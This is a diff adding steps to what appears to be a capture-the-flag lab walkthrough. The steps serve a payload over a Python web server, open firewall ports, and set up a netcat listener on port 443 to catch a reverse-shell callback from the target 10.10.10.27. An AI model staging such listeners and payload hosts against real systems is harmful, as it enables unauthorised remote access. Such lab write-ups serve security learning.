@@ -85,4 +85,16 @@ in the file type:
  
 However, it is important to change the ip in the beginning with your current vpn ip. (ifconfig and look for a tun adapter)
 
+Next, stand up a mini webserver in order to host the file. We can use Python.
 
+`python3 -m http.server 80`
+
+Next we have to install ufw on our machine as newer versions of kali don't have all tools installed from the beginning
+
+`sudo apt-get install ufw`
+
+Next setup a netcat listener on port 443 and use ufw to allow callbacks on port 80 and 443 to our machine 
+
+`nc -lvnp 443`
+
+`ufw allow from 10.10.10.27 proto tcp to any port 80,443`
